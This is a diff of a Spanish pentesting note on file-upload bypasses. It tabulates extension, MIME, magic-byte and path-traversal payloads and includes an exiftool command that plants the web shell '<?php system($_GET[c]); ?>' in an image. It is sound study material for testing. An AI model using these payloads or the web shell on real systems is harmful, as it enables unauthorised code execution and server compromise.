@@ -17,7 +17,6 @@ tags:
 En orden, de la capa más débil a la más dura: **extensión (negra → blanca) → `Content-Type` → magic bytes → polyglot**. En paralelo, si el nombre no se sanitiza, **path traversal** elige dónde cae. Si el archivo sube pero no ejecuta, el combo es [[LFI - inclusión local]].
 
 ## Extensión — lista negra
-
 `shell.php` bloqueado. Alternativas que el server igual ejecuta como PHP:
 
 | Payload | Por qué pasa |
@@ -31,8 +30,8 @@ En orden, de la capa más débil a la más dura: **extensión (negra → blanca)
 | `shell.php.jpg` `shell.jpg.php` | Doble extensión: gana la última si ejecuta por ella, o Apache mal configurado ejecuta cualquier `.php` en el nombre |
 | `shell.php:.jpg` `shell.php;.jpg` | Separadores que algunos parsers (IIS/NTFS ADS) cortan antes de guardar |
 
-## Extensión — lista blanca
 
+## Extensión — lista blanca
 `.jpg` obligatorio. Vías:
 
 | Payload | Por qué pasa |
@@ -41,6 +40,7 @@ En orden, de la capa más débil a la más dura: **extensión (negra → blanca)
 | `web.config` con handler de `.jpg` | Equivalente en IIS |
 | `shell.jpg` + [[LFI - inclusión local]] | Si no ejecuta solo, se incluye vía LFI (el combo) |
 
+
 ## Content-Type / MIME
 
 | Payload | Por qué pasa |
@@ -48,8 +48,8 @@ En orden, de la capa más débil a la más dura: **extensión (negra → blanca)
 | `Content-Type: image/png` en la parte multipart | Cambiar el header en la request (Burp) aunque el archivo sea PHP. Vence la validación que solo mira el `Content-Type` declarado |
 | `Content-Type: image/jpeg` | Ídem; probar varios tipos de imagen según lo que acepte |
 
-## Magic bytes / firma
 
+## Magic bytes / firma
 Cuando validan los primeros bytes del contenido:
 
 | Payload | Por qué pasa |
@@ -58,14 +58,13 @@ Cuando validan los primeros bytes del contenido:
 | `\xFF\xD8\xFF` + PHP | Firma JPEG por delante del payload |
 | `\x89PNG\r\n\x1a\n` + PHP | Firma PNG por delante |
 
+
 ## Polyglot — imagen válida + código
 
 Un archivo que **es** una imagen válida Y contiene PHP: pasa la validación de contenido (se abre como imagen) y ejecuta si se incluye/procesa como PHP. Se arma con `exiftool` metiendo el payload en un campo de comentario:
-
 ```sh
 exiftool -Comment='<?php system($_GET[c]); ?>' foto.jpg -o shell.php
 ```
-
 ## Nombre — path traversal
 
 | Payload (como nombre del archivo) | Qué logra |
@@ -73,6 +72,7 @@ exiftool -Comment='<?php system($_GET[c]); ?>' foto.jpg -o shell.php
 | `../../../var/www/html/shell.php` | Si el nombre no se sanitiza, elige **dónde** cae: sacarlo de un directorio no ejecutable al webroot |
 | `..%2f..%2f..%2fshell.php` | Ídem con la barra URL-encodeada cuando el filtro depura `../` literal |
 | `../existing.php` | Sobrescribir un archivo existente |
+
 
 ## Ejemplo — cadena de prueba típica
 
